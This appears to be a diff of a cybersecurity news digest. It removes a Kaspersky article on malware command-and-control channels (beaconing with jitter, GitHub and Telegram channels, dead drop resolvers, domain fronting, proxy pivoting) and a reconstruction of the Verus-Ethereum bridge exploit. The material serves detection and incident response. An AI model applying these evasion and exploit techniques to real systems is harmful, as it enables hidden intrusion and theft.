FBI wants anyone experiencing a cyberattack or intrusion to reach out to their local field office. “We want them to make the FBI part of their incident response plan, so that we can support them as a victim, so that we can attribute the activity, and so that we can impose cost on the cyber actors with the goal of shaping their future behavior,” Machtinger added. For defenders, the most important practice is to prepare for the speed of agentic attacks: “It's understanding the nature of the speed and broadness that these attacks are going to come, and preparing for that beforehand,” he said. “What it comes down to: you previously had a cushion from the time that the attacker got in, to the time that it took them to move laterally throughout your network to reach or achieve whatever goal they may have,” Goody told us. “But when they're moving at this pace within seconds, spotting the attack isn’t enough. By that time, they’re already out and done. Generating alerts isn’t the issue - it’s more about putting controls in place to control the blast radius of these compromises when they do happen, and to ensure that they have playbooks in place for when these attacks inevitably happen, and those playbooks can also serve as a means to automate some of the response.” What to do when you're defending Moses said the top advice he gives to defenders is to implement security fundamentals to protect their data and infrastructure from digital threats - “but faster.” “Proven defenses still work,” he said. “Agents have succeeded only where the basic hygiene was missing to begin with - default or hard-coded passwords, or keys left in code or public repositories, unauthenticated interfaces, unpatched software. Everybody needs to eat their vegetables, and if they don't eat their vegetables, they will be the low-hanging fruit that the AI gets to first. The hard part these days is the speed.” Additionally, treat AI systems as full production environments and defend them accordingly. As other security researchers said throughout the year, AI has become the weapon and the target, as models and other AI systems become high-value attack surfaces for criminals looking to steal corporate API keys and run their tasks using their victims’ tokens, copy proprietary AI outputs, or trick the AI into leaking sensitive internal data or taking unauthorized actions. “You need to make sure you have the right authentication,” Moses said. “You need network controls, least-privilege access,” and least-privilege access granted to agents or other AI systems doesn’t mean giving the AI the same access that you would a human, because agents are very good - and fast - at finding misconfigured repos and secrets. “The idea of security through obscurity, that you're going to hide in the size of the internet, and that you're not the lowest hanging fruit, but you're the next step up, so you should be pretty good - all of that is no longer in the playbook,” Moses said. “It’s in the same playbook as hope. Praying and hope is not a plan. In this case, praying doesn't hurt. But it's not an end plan.” All of the experts told us that they expect adversaries to become more sophisticated in how they use agentic hacking tools next year. They also anticipate responding to more agentic attacks - and, on the flip side, more AI-discovered vulnerabilities that are hopefully fixed before they are exploited. “Patching becomes an overnight emergency,” Kaiser said. “As we approach 2027, I expect to see more cyber attacks. I expect to see companies racing to patch. At the same time, we’re going to see more outages because defenders are rightfully racing.” At some point, she says, we’ll reach an equilibrium of sorts, where companies “use AI to find vulnerabilities in their existing security stacks, software, hardware, and they’ll fix it. And then we just have to worry about the new things coming down the pike.” ®
-
 ### [Cloaked Shopping Scam Hides Fake Stores Behind Ordinary-Looking Ads](https://blog.checkpoint.com/exposure-management/cloaked-shopping-scam-hides-fake-stores-behind-ordinary-looking-ads/)
 2026-12-28 · Check Point Blog · Check Point
 Evidence: first-party · single source · full text
@@ -8227,314 +8207,6 @@ Read the full report for the technical findings, indicators, and recommendations
 
 Schedule a demo to see how Check Point Exposure Management helps teams investigate and respond to brand impersonation.
 
-### [What happens after infection? A look at common C2 communication methods](https://securelist.com/tr/how-malware-communicates-with-c2-servers/122579/)
-2026-12-28 · Securelist (Kaspersky) · Kaspersky
-Evidence: first-party · single source · full text
-
-> Here’s what that looks like in the Kaspersky Anti Targeted Attack (KATA) interface: Reverse connection detection in KATA Attack examples As noted earlier, attackers commonly use...
-
-Introduction
-
-A command-and-control (C2) server is a key part of almost every attack. It lets attackers communicate with the malware, advance the attack, and control the infected host. Attackers use a range of techniques to make C2 traffic harder to detect. In this article, we look at how C2 servers and infected endpoints communicate, from the most common methods to rare and unusual ones. We also give examples of tools that implement each method and show how those methods are used in real-world attacks.
-
-Reverse connection
-
-A reverse connection is one of the most common ways malware communicates with a C2 server during initial infection. In this setup, the client initiates the connection to the C2 server and keeps it open during long sessions. Attackers use this method because it’s easy to implement. It also helps attackers bypass network restrictions. Because the reverse connection is outbound, it can slip past some security controls, such as firewalls that allow outbound traffic on common ports.
-
-Reverse connection flow
-
-As the diagram shows, the infected client initiates communication with the C2 server. The connection can start as soon as the malware runs or after a delay.
-
-Framework examples
-
-Let’s look at the network traffic a reverse connection generates. For this example, we’ll use a staged reverse TCP payload from the Metasploit C2 framework.
-
-Sample network traffic from a reverse connection
-
-A telltale sign of a reverse connection is that the traffic specifies which shell will be used for communication. You can use this information to write detection rules that spot this kind of activity on the network. Here’s what that looks like in the Kaspersky Anti Targeted Attack (KATA) interface:
-
-Reverse connection detection in KATA
-
-Attack examples
-
-As noted earlier, attackers commonly use this method to communicate with C2 servers. The Hacking Cat group’s attacks are one example (article in Russian). In its campaigns, the group used a classic reverse shell written in Go. The attackers used the shell to connect to the C2 server over WebSocket.
-
-The group later developed this basic reverse shell into a more advanced tool called Gorilla RAT, which kept the same C2 address. The Gorilla RAT agent multiplexes TCP tunnels over a single WebSocket session, forwarding the operator’s connections to services on the victim’s internal network, such as RDP. The same channel transfers files as Base64-encoded payloads in JSON messages and carries commands for controlling the infected system through VNC. In effect, this behaves like a bind connection (covered next): the outbound channel is just the transport the operator uses to reach services running and maintained on the target host.
-
-Bind connection
-
-A bind connection, where the malware binds to a socket, is a less common way to communicate with a C2 server because of certain limitations. Here, the malware sets up everything needed to communicate with the server: it opens ports, creates sockets, and keeps them active. The attacker then initiates a connection to the victim’s system. Attackers rarely use this method because it often requires configuration changes on the victim’s system, which makes the activity easier for security tools to detect. NAT is another limitation because it can block inbound connections from outside the network.
-
-Bind connection flow
-
-As the diagram shows, once the malware starts, it runs the server side of the connection on the target host. The attacker then connects, establishing a session.
-
-Framework examples
-
-Let’s look at the network traffic this communication method generates. As before, we’ll use a bind TCP payload from the Metasploit C2 framework.
-
-Sample network traffic from a bind connection
-
-When you analyze the network traffic, you can spot telltale artifacts in requests that show a bind connection is being set up. You can use this information to write a detection rule that spots similar activity on the network. Here’s what that looks like in the KATA interface:
-
-Bind connection detection in KATA
-
-Attack examples
-
-Firewalls and NAT often block bind connections in modern enterprise environments, so attackers adapt the technique. For example, they turn to traffic tunneling. This makes it possible to emulate bind connection logic without triggering perimeter defenses.
-
-The 4BID group is a case in point: it used Dev Tunnels, a tool designed to securely expose developers’ local servers to the internet.
-
-Here’s how the compromise worked: the attackers used custom scripts to check whether the tool was already on the system and download it if needed. When Dev Tunnels started, it generated a unique authorization code and a link for signing in through a browser. Both were saved to a text file on the compromised machine.
-
-In its final and most important step, the script automatically opened ports and created the tunnel. This gave the attackers reliable, direct access to the compromised host from outside the network, with the connection disguised as legitimate Microsoft traffic. In effect, it worked like a classic bind shell.
-
-Beaconing
-
-Beaconing is one of the most common ways agents communicate with a C2 server. What sets beaconing apart is that the agent checks in periodically, typically at fixed or randomized intervals. The server usually queues tasks, and the agent retrieves them the next time it connects. This way, the operator doesn’t have to connect right after infection. The server may be unreachable at that point, either because it has been blocked or because it’s deliberately kept offline to lower the odds of the payload being detected.
-
-The following diagram shows how this type of communication works.
-
-Beaconing flow
-
-As the diagram shows, the infected host sends requests to the server at regular intervals. Once the server is available, it responds to the host and communication begins.
-
-Framework examples
-
-Let’s see how beaconing shows up in network traffic. For this example, we’ll use a basic HTTP agent from the AdaptixC2 framework. To make the pattern easy to see, we’ll start with a basic listener configuration: a fixed check-in interval, no detection evasion techniques, and no operational security (OPSEC) measures.
-
-Example of beaconing over HTTP
-
-The agent checks in with the C2 server to retrieve its assigned tasks and send back any results it has collected. This exchange lets the operator control the agent through a series of separate check-ins.
-
-When check-ins occur at fixed intervals, they form a clear pattern. If the requests also share the same structure, that pattern can indicate beaconing.
-
-Example of beaconing at four-second intervals
-
-Regular timing alone doesn’t prove that traffic is malicious. Legitimate applications can behave the same way when they send periodic requests to signal that they’re still running.
-
-To make the timing less regular, agents can use jitter, a setting that randomly varies the delay between requests. Instead of waiting for a fixed period, the agent picks a delay within the configured range. This makes it harder to detect beaconing by comparing request intervals.
-
-Requests with jitter
-
-Jitter changes the timing, but other signs of automated communication can remain. So it’s worth looking at check-in intervals alongside other signals, such as how long the activity lasts and how much data is transferred. If you have access to the HTTP content, you should also examine the structure of requests and responses. Together, these observations help you judge how suspicious the communication is, even when the intervals aren’t identical.
-
-Beaconing detection in KATA
-
-Attack examples
-
-In addition to AdaptixC2, attackers often use the better-known Cobalt Strike framework, whose agent also beacons when communicating. One example is the Notepad++ supply chain attack, which used Cobalt Strike Beacon. This is a lightweight, asynchronous post-exploitation agent that gives operators control over a compromised system. Its architecture is built around communication between the target machine and a central C2 server. Beacon spends most of its time asleep. It wakes up periodically to check the server for queued tasks, runs them, and sends back the results. To complicate analysis, the jitter setting makes connection intervals unpredictable.
-
-A key feature of Beacon is its support for Malleable C2 profiles, which offer flexible ways to encode and disguise network traffic so it resembles legitimate requests to popular services. Beacon carries out operations entirely in memory. It can inject code into legitimate Windows processes and run Beacon Object Files (BOFs), small pieces of C code that execute without accessing the disk or creating new processes. This gives the agent a wide range of capabilities while keeping it stealthy and leaving few artifacts on the system.
-
-Living-off-the-land C2
-
-How often the agent checks in matters, but so does the infrastructure that carries the C2 traffic. Another option is to route C2 traffic through legitimate third-party services while keeping the beaconing traits described above.
-
-Living-off-the-land C2 (LOLC2) is a technique that uses legitimate third-party services to communicate with a C2 server. That way, seemingly harmless services become part of the attackers’ C2 infrastructure.
-
-Which platform attackers pick depends on whether the agent can reach it and whether it lets them post and read data. Messaging apps, file storage services, collaborative development platforms, and other services can all serve this purpose. Attackers use built-in features such as messaging, file storage, posting, and API access to deliver tasks to the agent and return results to the operator. An API makes the exchange easier to automate, but it isn’t required. Depending on the setup, the service can support either one-way or two-way communication.
-
-In one scenario, the operator and agent exchange data through content posted on the service. The operator posts a task, and the agent reads and executes it. The agent then posts the result for the operator to retrieve later. The C2 server still controls the agent, but the agent doesn’t need to connect to it directly: tasks and results pass through the platform’s built-in features.
-
-LOLC2 communication flow
-
-Framework examples
-
-To show how this method works, we’ll use the Mythic framework and the Athena agent with the GitHub C2 profile. We’ll cover only the basics of this LOLC2 method. For a detailed analysis of this and other profiles, see the article on the Mythic framework.
-
-The GitHub profile uses two of the platform’s built-in features for communication between the agent and the Mythic C2 server: issue comments and files in a designated repository. GitHub stores these messages and uses webhooks to notify the profile’s server-side component of new events. This turns the platform into a single C2 channel linking the agent and the Mythic server.
-
-The profile uses two issues to exchange messages through comments: one for messages from the agent and the other for messages from the profile’s server-side component. The comments contain the messages that the agent and the Mythic server process.
-
-Example of a Mythic agent communicating with a C2 server through GitHub
-
-Decoded agent message, with the AES-encrypted portion following the UID
-
-At first glance, this activity can look like normal repository use and raise no suspicion. To detect this kind of communication, you need to look at several signals together: the sequence of requests to the same repository, the characteristics of the objects created, and the structure of the messages exchanged. Individual signals can also occur in legitimate activity, but together they can indicate that a specific C2 profile is in use.
-
-The example below shows how KATA detects LOLC2 activity.
-
-LOLC2 detection in KATA
-
-Attack examples
-
-Besides GitHub, attackers often use Telegram for LOLC2: the messaging app has extensive features for building bots. Firewalls also rarely block traffic to Telegram servers because the app is widely and legitimately used at work. Attackers often exploit this.
-
-One example is recent activity by the Armored Likho group (article in Russian). The attackers created BusySnake RAT, a tool that communicated with its C2 server through Telegram. In the cases we investigated, the malicious payload was delivered through DLL sideloading: a legitimate process was forced to load a modified library that decrypted embedded configuration data and launched the stager.
-
-After setting up the environment, the stager launched a Telegram bot in polling mode. To prevent takeover or analysis by researchers, the bot strictly filtered incoming messages: it checked each request’s user_id against the hardcoded ADMIN_ID in its configuration. Only if the check passed would the bot accept the /start command or arbitrary text messages, treating them as instructions to run in the compromised host’s command shell.
-
-Dead drop resolver
-
-Attackers can use a legitimate service not only to transmit commands and results but also to publish the address of their C2 infrastructure. This technique is known as a dead drop resolver (DDR). The attacker posts the C2 server address on a legitimate third-party service. The address can appear anywhere on the service: in a post, a comment, a profile status, or a file in a Git repository. The agent retrieves the address from the resource, decodes or decrypts it if needed, and uses it to connect to the C2 infrastructure.
-
-This way, the legitimate service tells the agent where to find the C2 server. By changing the published data, the attacker can redirect agents to different infrastructure without updating their executables.
-
-The following diagram shows how this works.
-
-Dead drop resolver communication flow
-
-As the diagram shows, once the malware starts, it requests information from a legitimate third-party service, then begins communicating with the C2 server.
-
-Framework examples
-
-Let’s look at the network traffic from a sample that uses a dead drop resolver. We’ll trace how the agent retrieves the C2 address from a legitimate service and then communicates with the C2 infrastructure.
-
-In this example, GitHub Gist serves as the dead drop resolver: a file hosted on the service provides the address the agent uses to connect to the C2 infrastructure. The agent already knows which resource to query for the C2 server address.
-
-In network traffic, communication with the DDR shows up as a sequence of requests from the agent. A request to GitHub Gist alone doesn’t reveal what the downloaded content is for. But when the same agent then connects to the address in the response, it ties the two stages together and reveals the intermediate resource’s role.
-
-Retrieving the C2 server address
-
-In this case, the ngrok URL points to an external tunnel that the agent can use to connect to the C2 server. Once the agent has the tunnel endpoint address, it starts beaconing as described earlier: it sends requests to the C2 server at set intervals.
-
-Agent beaconing
-
-In short, what sets this approach apart is how the agent obtains the C2 address. After that, communication follows one of the patterns described earlier in the article.
-
-The malware uses an intermediary service to look up its C2 address, but its message structure and communication patterns remain the same. For example, KATA detects activity from a Havoc agent that uses DDR based on indicators specific to the framework.
-
-Dead drop resolver detection in KATA
-
-Attack examples
-
-PassiveNeuron’s activity is a clear example of DDR in action. In the 2024 samples, the NeuralExecutor implant read C2 server addresses directly from a hardcoded configuration. In the 2025 versions, the attackers switched to resolving those addresses dynamically through external resources to make their infrastructure more resilient.
-
-In the updated setup, the malware retrieved the contents of a text file from a public GitHub repository. To locate the data, the algorithm scanned the file for two unique string delimiters: wtyyvZQY (the start marker) and stU7BU0R (the end marker). The malware extracted the string between the markers, decoded it from Base64, and then decrypted it with AES to obtain the C2 server’s current IP address or domain.
-
-Peer-to-peer connection
-
-A running agent doesn’t always have the internet access it needs to communicate directly with the C2 server. However, it may be able to reach another host on the same network that runs an agent with access to the C2 server. A peer-to-peer connection lets the agent communicate through an intermediary host instead of connecting directly to the C2 server.
-
-This communication method is often used to control botnets. In this setup, only one node on the network needs a connection to the external C2 server. The other hosts connect to that node and pass commands along the chain. Attackers use this setup to control multiple hosts without exposing all infected machines to detection at once.
-
-Peer-to-peer connection flow
-
-Framework examples
-
-To show how this works, we’ll use a flat network with the following setup:
-
-The Mythic C2 server is at 192.168.70.134.
-
-Host 1 is at 192.168.70.136.
-
-Host 2 is at 192.168.70.133.
-
-Both hosts run the cross-platform Poseidon agent, but the key point is that Host 2 doesn’t communicate directly with the C2 server. We’ll also leave Mythic’s default AES-256 encryption off in this example so we can see the data sent over the network.
-
-The agent on Host 2 waits for a connection from the parent agent on Host 1, which relays traffic between Host 2 and the C2 server.
-
-Starting the agent on Host 2
-
-Before establishing the P2P connection, the parent agent needs to connect to the C2 server. In our example, it connects over HTTP.
-
-Network traffic between Host 1 and the C2 server
-
-When the agent successfully communicates with the C2 server, we see a block of Base64-encoded data in the network traffic, a pattern typical of Mythic agents. Decoding the data reveals the agent’s familiar message structure.
-
-513e38d5-b224-49e9-acbd-dcc032f7eab9{"action":"get_tasking","tasking_size":-1}
-
-In this setup, Host 1 communicates directly with the C2 server. Host 2 waits for the agent on Host 1 to connect so it can communicate with the C2 server through that agent. To set this up, we use the C2 server to initiate a connection from the agent on Host 1 to the agent on Host 2.
-
-Initiating the peer-to-peer connection
-
-Once the peer-to-peer connection is established, the agent on Host 1 connects to the agent on Host 2 over TCP.
-
-Network traffic from the peer-to-peer connection
-
-This lets Host 2 communicate with the C2 server through the agent on Host 1. Attackers can use this setup to run commands, collect data, or perform other operations. All communication takes place without a direct connection between Host 2 and the C2 server.
-
-The network traffic again shows a familiar block of Base64-encoded data. Once decoded, it looks like this:
-
-Agent communication with the C2 server through an intermediary agent
-
-You can use these artifacts to write a detection rule. Here’s what a KATA alert looks like:
-
-Peer-to-peer agent detection in KATA
-
-Attack examples
-
-Attackers use a compromised perimeter host as a bidirectional proxy gateway. In some cases, this lets them bypass strict firewall and internal network segmentation rules because the trusted process itself initiates the key outbound connections from inside the network rather than from outside.
-
-In modern targeted attacks, however, P2P communication has evolved from simple message exchange into a sophisticated way to redirect traffic, known as pivoting. For example, the Storm-2603 group exploited Microsoft SharePoint vulnerabilities to deploy a fileless web shell directly in the memory of an IIS worker process. The web shell’s main component is a custom module called G.cs that runs in memory.
-
-Rather than opening conventional reverse shells, the module intercepted HTTP requests and dynamically opened direct TCP connections to arbitrary hosts on the victim’s internal network, such as domain controllers or internal database servers.
-
-The malicious module linked the sockets for the new internal TCP connection to the HTTP read and write channels. This let it relay traffic in both directions between the attacker and the target. To keep tunnel throughput high and avoid disrupting the legitimate web service carrying the tunneled traffic, the malware programmatically changed the .NET ThreadPool settings to raise the limits on concurrent operations. This gave the attackers interactive access to deeply isolated infrastructure segments while making all their P2P activity look like legitimate traffic from a trusted web application.
-
-Traffic proxying
-
-We’ve looked at how agents communicate without a direct connection to the C2 server. This can also be viewed as request proxying, but indirect communication doesn’t always require agents. Traffic proxying means routing data between a compromised host and a C2 server through an intermediary proxy server or a chain of proxies.
-
-On the infected host, only connections to the proxy server’s address are visible. There are no direct connections to the C2 server.
-
-The key feature of this approach is that it hides the actual address of the attacker’s C2 infrastructure from network monitoring tools. This setup makes it harder to identify the C2 infrastructure through network traffic analysis because the observed destination address doesn’t necessarily belong to the attacker. Legitimate proxy services, cloud platforms, and common network protocols complicate detection even further.
-
-Proxy communication flow
-
-Let’s look at some common ways attackers use proxies for this.
-
-Domain fronting
-
-This technique disguises network traffic by using one domain name at certain stages of connection setup and a different one as the actual destination of the HTTP request.
-
-Classic domain fronting relies on a content delivery network (CDN) or another intermediary HTTP service. The client specifies one domain when establishing the TLS connection, but the HTTP request can specify a different domain in the Host header (HTTP/1.1) or the :authority pseudo-header (HTTP/2). If the intermediary allows this mismatch, it can route the request to another resource on the same CDN, where the attacker’s infrastructure actually sits.
-
-Modern CDN providers often restrict or block classic domain fronting altogether. Domain fronting can also be detected by checking for mismatches between the TLS Server Name Indication (SNI) extension and the HTTP Host header, and by analyzing HTTP traffic patterns, certificates, and connection behavior.
-
-So domain fronting isn’t a universal proxying technique: whether it works depends on the provider’s routing behavior and policies.
-
-Example of domain fronting in network traffic
-
-The screenshot shows a DNS lookup for one domain. Once the IP address was returned, the HTTP Host header specified a different domain hosted at that same IP address, so the HTTP request went to the second domain.
-
-Security solutions can effectively detect domain fronting by looking for the mismatches described above. The example below shows how KATA detects this traffic.
-
-Domain fronting detection in KATA
-
-SOCKS
-
-SOCKS is a network proxy protocol that relays traffic between a client and a remote resource through an intermediary server. Unlike an HTTP proxy, SOCKS operates at a lower layer and isn’t tied to a specific application protocol.
-
-The most common versions are SOCKS4 and SOCKS5. SOCKS5 supports TCP connections, UDP datagrams, and several authentication methods.
-
-SOCKS doesn’t encrypt traffic on its own, so data confidentiality depends on additional protocols.
-
-HTTP-over-SOCKS5 connection setup and initial data transfer
-
-The screenshot below shows the structure of the first packet in a SOCKS5 handshake.
-
-First packet in a SOCKS5 handshake
-
-You can use this packet structure to write a rule that detects SOCKS5 connections.
-
-SOCKS detection in KATA
-
-Attack examples
-
-Recent activity by the Arra Ghouls group (article in Russian) shows how attackers use proxies to hide the real address of a C2 server. Instead of connecting directly to the primary C2 server, the Arra RAT backdoor routed its traffic through an intermediary proxy. The proxy acted as a buffer: it accepted the outbound connection from the victim’s system and transparently forwarded it to the actual Havoc C2 server, which listened on internal port 4444. This completely hid the real IP address of the attackers’ infrastructure from direct scans.
-
-The setup worked by encapsulating multiplexed TCP traffic in HTTP requests. To keep the connection stable, the Trojan opened an outbound TCP channel to the proxy server with a 10-second timeout, using URI endpoints such as /tunnel/push?id={client_id} and /tunnel?id={client_id}. All control traffic between the agent and the server was also encrypted, so conventional firewalls and proxies couldn’t read it through deep packet inspection or man-in-the-middle interception. As a result, the victim’s network monitoring tools saw only seemingly legitimate HTTP traffic to the redirector’s external IP address.
-
-Conclusion
-
-We examined the main ways C2 servers communicate with infected hosts, from conventional approaches that are easy to implement to more complex and sophisticated techniques.
-
-As we’ve seen, the evolution of command-and-control methods directly reflects advances in defenses. In the early days of cybercrime, attackers could get by with a simple reverse connection on a nonstandard port. Today, a successful attack means blending in with legitimate network traffic, using cloud services and messaging apps, and even adopting decentralized architectures that eliminate direct contact with the attacker’s infrastructure.
-
-Here are the key findings from our research:
-
-No single C2 communication method works in every situation. Attackers choose an approach based on the malware they’re using and the characteristics of the target infrastructure.
-
-Modern attacks use hybrid setups. Attackers rarely rely on a single method. Combining techniques makes the C2 channel harder to detect and block. One example is using legitimate web services as dead drop resolvers before switching to living-off-the-land techniques.
-
-The line between malicious and legitimate activity is blurring. When attackers send commands through popular cloud platforms, CDNs, messaging apps, and enterprise protocols, traditional signature- and reputation-based network detection becomes ineffective.
-
-Security professionals therefore need to move beyond perimeter defenses to deeper behavioral analysis. To detect modern C2 channels, you need to watch for behavioral anomalies, analyze encrypted traffic with TLS inspection, monitor DNS queries, and flag unusual communication between internal hosts.
-
-Understanding how each of these methods works is the first and most important step toward effective detection and response. It helps security teams build a sound defense strategy and respond to incidents promptly.
-
 ### [A week in security (December 21 – December 27)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-21-december-27-2)
 2026-12-28 · Malwarebytes Labs
 Evidence: first-party · single source · full text
@@ -8567,7 +8239,7 @@ Malwarebytes Mobile Security protects you from phishing, scam texts, malicious s
 
 ### [Intruder Breached Mistral AI's Vibe Sandboxes, Exposure of Customer Code and Secrets Unresolved](https://thehackernews.com/2026/12/intruder-breached-mistral-ais-vibe.html)
 2026-12-28 · The Hacker News · Bitdefender
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > Only sandboxes created on November 3 and 4 and active during the attack could be reached, and nothing shared with Vibe after November 4 is affected
 
@@ -8654,10 +8326,6 @@ Most companies train employees to spot phishing emails, not fake calls, fake vid
 That's the whole point of a red team: find out where that trust actually breaks, before an attacker does. Call the helpdesk with a cloned voice and see if a password gets reset without a fight. Have a deepfaked executive ask finance to wire money, and see whether that second-channel rule holds or gets waved through under pressure. Then look past whether it worked: what data got handed over, what objectives got met, and, most importantly, who noticed and what was the response. Most SOCs are built to catch malware. Few have ever had to catch a login or request that looked completely legitimate.
 
 Sophos Red Team runs thousands of offensive security engagements every year. It's our passion and we know how quickly security needs can shift: a routine web app pentest booked in January can turn into an urgent request for a stolen-identity assumed breach by March. From Offensive Security services, to DFIR & Readiness Services, our Security Services Retainer gives you a catalog of services to draw from and the flexibility to pivot whenever priorities do. If that's useful to you, please get in touch, we're happy to help.
-
-### [Vodafone hit by cyberattack before Christmas](https://news.google.com/rss/articles/CBMivgFBVV95cUxPZmJ5Nk4wQUVtTE5xUlpnaEdPM2VXS1VMSFJwTjlTaHg5cGpUX05pdTItN0xoNlNVSFE0bFhLemw3LUxQa2YtSTJzdWRrXy1aN1hTTDFGLWx2UnkwZGFmdTFWNktKeFh6UkNJSlpCTTFzN0JNaTFpdkVQdG96dVdNVW13V2k0ai14N1o2aU45VEU2M2dPMWplV1N6YTlrME12WVExVFNDWmhPMkYyNmktVHpXRk1oR1dzeHZfa2J3?oc=5)
-2026-12-27 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
 
 ### [Nexi Breach Exposes Card Data From About 42,000 Transactions, Including Some CVVs](https://thehackernews.com/2026/12/nexi-breach-exposes-card-data-from.html)
 2026-12-26 · The Hacker News
@@ -9398,14 +9066,6 @@ In addition, Dray Agha, senior manager of tactical response at managed detection
 Agha warned that attackers will keep refining these tools and pairing them with standard models that are already quieter and cheaper to run. In the meantime, attackers are getting ahead of defensive responses by sacrificing stealth for speed.
 
 That means, Agha said, “defenders must ensure their response time is at machine speed, not human speed.”
-
-### [Hacker couple stole CEO's business phone number by sweet-talking the carrier's customer service agent](https://www.theregister.com/security/2026/12/24/hacker-couple-stole-ceos-business-phone-number-by-sweet-talking-the-carriers-customer-service-agent/5318323)
-2026-12-24 · The Register Security
-Evidence: press · single source · full text
-
-> Our tale of whoa comes courtesy of Andreas Huttenrauch, founder and CEO of InfoLobby, a software company that runs an online database app for businesses
-
-Welcome back to PWNED, the column where we hope that you have locked down all your key accounts before going offline for the holidays. This week, we’re sharing the sad tale of someone who did nothing wrong but still had a key account taken over thanks to some convincing social engineering. Our tale of whoa comes courtesy of Andreas Huttenrauch, founder and CEO of InfoLobby, a software company that runs an online database app for businesses. Huttenrauch, like many small business owners, has a business phone which is linked and serves as a second factor for a number of his accounts. One day, his phone had no service. He waited an hour, thinking it was a network issue, and then he called the carrier. He then found out that a helpful customer service agent had gotten a very sympathetic phone call from a man and a woman who pretended that it was their account and they had lost access to it. “They posed as a husband and wife, called the carrier's customer support, and convinced the agent that the account belonged to them,” Huttenrauch said. “The account had a PIN on it; they got past that too, and the agent gave them access. They moved my number to a SIM in their own phone and added another line to the account for themselves.” The thieves tried to use the phone access to get into Huttenrauch’s email account, because the phone was the second-factor in his authentication. However, because he had a strong password they couldn’t guess, they failed. He called his carrier four separate times over a two-day period and had to show proof that he was, in fact, the business owner. It was harder for him to get the account back than it was for the thieves to steal it. “Getting the account back took four calls over two whole days with the carrier, explaining over and over that I was the real customer,” he said. “The attackers needed one phone call; I needed four and proof of incorporation.” He was very fortunate that the attackers didn’t manage to break into his email account or any of his other accounts. They could have done a lot more damage, including phishing clients or partners or even getting into financial accounts. As for the carrier, they never explained exactly why their agent did not enforce the PIN requirement when changing the phone number over to the thieves’ SIM. “Alledgedly the man and woman were both on the line with the agent at the same time and managed to convince them that it was their account,” Huttenrauch said. “The carrier's security team wouldn't go into too much detail, except to say that law enforcement was involved.” Our lesson here is that, unfortunately, even when you do your best to lock down your accounts, another person you don’t control could compromise your security. However, you can limit the damage if you’ve got strong passwords – and use multi-factor authentication that’s not an SMS message. ®
 
 ### [Ransomware as a Business Model: Inside the Cybercrime Economy](https://blog.checkpoint.com/security/ransomware-as-a-business-model-inside-the-cybercrime-economy/)
 2026-12-24 · Check Point Blog · Check Point
@@ -11265,204 +10925,6 @@ Socket advised organizations to block 3.0.6, pin to 3.0.5 or another verified re
 
 Karne offered similar advice, noting that the malicious code still ran on import despite the coding error. “Where the package was imported or execution cannot reasonably be ruled out, I would rotate credentials accessible to the affected process, prioritizing production secrets,” Karne said.
 
-### [The signed checkpoint that told two different stories: the Verus-Ethereum incident](https://securelist.com/a-dfir-look-on-the-verus-ethereum-cross-chain-incident/122509/)
-2026-12-23 · Securelist (Kaspersky) · Check Point
-Evidence: first-party · single source · full text
-
-> The attacker was able to present proof material that fit the root Ethereum trusted, then requested payouts that were not supported by a legitimate source-chain transfer of...
-
-Introduction
-
-On 23 July 2026, the Verus-Ethereum bridge lost millions of dollars in a cross-chain attack. Public sources state the losses amounted to approximately $7.32 million to $7.54 million. Without a single broken signature or stolen validator key, the attacker took advantage of the way two implementations understood the same signed message: while Verus saw one state root, Ethereum accepted another. This mismatch, insufficient to empty the bridge by itself, was compounded by a second weakness concerning the relationship between a transfer proof and the actual value that had been exported from Verus. The attacker was able to present proof material that fit the root Ethereum trusted, then requested payouts that were not supported by a legitimate source-chain transfer of equivalent value.
-
-In this article, we will walk through the reconstruction of the attack, the code behavior behind it, and the investigation steps that matter for DFIR teams.
-
-How this was possible
-
-A cross-chain bridge makes assets usable across blockchains that do not share the same transaction history. If a user exports an asset from Verus and expects an Ethereum-side release, Ethereum needs reliable evidence that the source transaction really happened and that the requested amount is authorized.
-
-The Verus-Ethereum bridge uses notarizations to move trusted chain information between the systems. A notarization is a signed checkpoint containing information about chain state. Part of that information is a collection of proof roots, each linked to a system ID and a state root. A state root is a compact cryptographic commitment to data, used later to check whether a claimed transaction or export belongs to the accepted state.
-
-The expected flow is straightforward. Verus notaries sign checkpoint data, which is then relayed to Ethereum along with the signatures. Ethereum verifies the notarization and stores a trusted root. When an import request arrives later, the bridge checks its proof against that root before releasing assets.
-
-A signature is proof that a message was signed by the expected notaries, but it does not guarantee that two different programs will interpret every field in that message the same way. The attack revolved around this very mechanism: while the signature was valid, the meaning of the signed data was not consistent across the two systems.
-
-Attack timeline
-
-Below is the attack timeline, as confirmed by public sources. Interestingly, the attacker first performed a small legitimate VRSC export to influence the proof root and gain Ethereum’s trust, and then used that position to submit a fabricated import.
-
-Reconstructed sequence of notarizations, Ethereum state updates, and the final import
-
-Stage 1: place the conflicting data in notarizations
-
-The malicious entries appeared in serialized notarizations on Verus. From the viewpoint of the code path that inserted proof roots into a map, an earlier genuine Verus root could remain effective while later duplicate entries were present in the same signed object. This means that notary signatures could validate the legitimacy of a serialized message even if it was compromised, without the notaries recognizing that the same data would produce a different trusted state root when processed by Ethereum.
-
-Stage 2: create a small, genuine export path
-
-At 01:48 UTC, the attacker started a 0.01 VRSC cross-chain request. That transaction was processed through the normal converter and export workflow. This step matters because the legitimate export introduced real bridge-related transaction structure and references that could be reused while constructing the malicious proof. A legitimate-looking export path was mixed into an otherwise fraudulent authorization request.
-
-Stage 3: carry signed data into Ethereum
-
-Public notary evidence showed that malicious notarizations were relayed by two Ethereum transactions calling setLatestData() at 03:23:35 and 03:41:47 UTC. In the destination parser, the later Verus entries could overwrite the root chosen earlier in the loop. The resulting trusted root matched the root needed for the attacker’s later fabricated proof.
-
-Stage 4: submit the fabricated import
-
-At 03:45:59 UTC, the attacker submitted the final Ethereum import. Selected proof root components came from the prior export path, while other components were constructed so that the resulting proof aligned with the root already accepted on Ethereum. Specifically, the threat actor introduced changes to fields in the CrossChainExport structure, including hashtransfers, numInputs, and firstinput. The contract then released assets from its reserves.
-
-The bridge payout is reported to be between about $7.32 million and $7.54 million across public sources. The discrepancies between these figures stem from different reporting and valuation methods.
-
-The first failure: different state roots for the same notarization
-
-The attacker placed additional Verus proof roots after legitimate entries in notarization data. The earlier entry pointed to the genuine state root. Later entries for the same system ID pointed to a malicious root chosen for the attack. Eleven legitimate notary daemons validated the notarization using the Verus-side interpretation and signed the serialized bytes.
-
-Let’s look at how the two blockchains handle proof roots.
